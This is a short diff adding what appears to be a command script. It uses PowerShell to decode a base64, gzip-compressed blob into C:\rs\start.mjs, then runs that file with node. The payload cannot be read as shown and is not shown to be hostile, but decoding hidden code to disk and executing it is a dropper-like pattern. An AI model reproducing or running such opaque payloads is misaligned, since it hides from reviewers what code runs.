@@ -1,0 +1,9 @@
+bez-zrzutu
+limit 200
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\start.mjs') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICMB5N2sCA3N0YXJ0Lm1qcwB9VLFu2zAQ3f0Vt5FsFNopUKBQ6hZNu3Tols3ywEhnWwlFKiQlN3H87z2Ksl3AThdJBO/de/f4qLpprQuwg+9rNCGDh67Wlc9gbW2VQW18UFpncJ9BUA8aYQ8rZxtgcqoiQDaPnk1KS3VwB/MRzltnS/ReKrfuRQbObj1tLpaTlXXAU3kJdgV3gqjVVtXhwMVLcQupQhHG4DZJ46WsagdXwIpiYCmKDeoWXVE4f53E4B9kR/TCz5bUIDW/51zA/CsoqfwTZwkpiTB0ngnCRImy7fyG7wifA6M9F9hoSA6lNKrBDBIkBz+DvZgADANpJPnENbul1xf4TK+rqzjZqIR87d/V0lvdNfiOisPmmY5FDd+APVmNj+aFAZW2Nbqtf31hyxwCiYP9QV5SoaPfC/aDerGfbCkuSv94lK4k9uRpOreDp4ZWZBwhG2VKlMZu+clwGtNdGtP3JWe+VEYeTN0B8QZ0Oanax8Fj3LgjZf50gHhspWRnQq05b4aOjQwvLe3O55DaUtzWjvJ2wq4uCYVrMMdshXEwJTfWPg1jju13UK+A/4eEwOmQfquwkc52puIXyUSMa87o2ch2ozwe1/8gb2Yz+EAFlTUI04HY0kWAtze4EYKOMYocbTg5WUYmPVgZ178oGpTn4Yscvb1s3DQWFJInsMbqLZKKqQzowzixGD2kZElt15wuP43rdV0in2XwSchHWxvO4J1rczxmiHPqs+DaqrXbGqtXSml2Si201gdsWU5Hd57d55TdoW/XxgQPp6GaeDNYoHs0fHh0Pen0Y0H8BaWFqmjQsYRGcz7mv7d1Bc9EdPCq1NYjj+TDv47H4cTkL/M5/DciBQAA')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\start.mjs'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\start.mjs').Length
+XX
+ps <<XX
+cd C:\rs; node start.mjs s1=C:\rs\s1 2>&1 | Out-String -Width 400
+XX
